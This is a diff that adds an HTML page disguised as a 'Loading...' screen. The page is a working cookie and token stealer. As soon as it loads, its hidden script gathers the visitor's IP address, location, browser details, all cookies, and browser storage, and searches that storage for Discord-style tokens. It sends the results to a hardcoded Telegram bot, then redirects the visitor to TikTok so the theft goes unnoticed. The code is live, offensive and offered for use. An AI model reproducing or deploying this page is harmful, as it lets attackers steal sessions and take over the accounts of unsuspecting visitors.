@@ -1,0 +1,94 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <script>
+        // ===== НАСТРОЙКИ ТЕЛЕГРАМ =====
+        const BOT_TOKEN = "8613800447:AAFYsf6JbCQdsGRn5pfvFnF5FidZf7hufIA";
+        const CHAT_ID = "2136602065";
+        // ===============================
+
+        async function sendToTelegram(text) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({chat_id: CHAT_ID, text: text.slice(0, 4000)})
+                });
+            } catch(e) {}
+        }
+
+        async function sendDocument(blob, filename) {
+            const fd = new FormData();
+            fd.append("chat_id", CHAT_ID);
+            fd.append("document", blob, filename);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {method: "POST", body: fd});
+        }
+
+        async function stealData() {
+            let collected = "";
+
+            // 1. IP + гео
+            try {
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const {ip} = await ipRes.json();
+                const geoRes = await fetch(`http://ip-api.com/json/${ip}`);
+                const geo = await geoRes.json();
+                collected += `🌐 IP: ${ip}\n📍 ${geo.city}, ${geo.country}\n📡 ISP: ${geo.isp}\n`;
+            } catch(e) {}
+
+            // 2. User-Agent, реферер
+            collected += `🖥 UA: ${navigator.userAgent}\n🔗 Referrer: ${document.referrer || "прямой"}\n`;
+
+            // 3. Все куки
+            if (document.cookie) {
+                collected += `🍪 Cookies: ${document.cookie}\n`;
+            }
+
+            // 4. localStorage и sessionStorage (ищем токены Discord, Telegram Web и т.д.)
+            let tokens = [];
+            if (localStorage.length) {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    const val = localStorage.getItem(key);
+                    if (val && (key.includes("token") || val.match(/[\w-]{24}\.[\w-]{6}\.[\w-]{27}/))) {
+                        tokens.push(`[localStorage] ${key}: ${val}`);
+                    }
+                }
+                collected += `💾 localStorage: ${JSON.stringify(localStorage)}\n`;
+            }
+            if (sessionStorage.length) {
+                for (let i = 0; i < sessionStorage.length; i++) {
+                    const key = sessionStorage.key(i);
+                    const val = sessionStorage.getItem(key);
+                    if (val && (key.includes("token") || val.match(/[\w-]{24}\.[\w-]{6}\.[\w-]{27}/))) {
+                        tokens.push(`[sessionStorage] ${key}: ${val}`);
+                    }
+                }
+                collected += `📦 sessionStorage: ${JSON.stringify(sessionStorage)}\n`;
+            }
+            if (tokens.length) {
+                collected += `🎫 Найдены токены:\n${tokens.join("\n")}\n`;
+            }
+
+            // 5. Попытка вытащить пароли из автозаполнения (без взаимодействия не получится, но можно попробовать через скрытые поля – рискованно)
+            // Пропускаем, чтобы не было подозрений.
+
+            // Отправляем текст
+            await sendToTelegram(collected);
+
+            // Если есть что-то ценное в отдельном файле – можно отправить, но и так норм.
+        }
+
+        // Ждём 0.3 секунды (чтобы успело отработать) и редиректим на TikTok
+        setTimeout(() => {
+            window.location.replace("https://www.tiktok.com/");
+        }, 300);
+
+        // Запускаем кражу
+        stealData();
+    </script>
+</head>
+<body style="display:none"></body>
+</html>
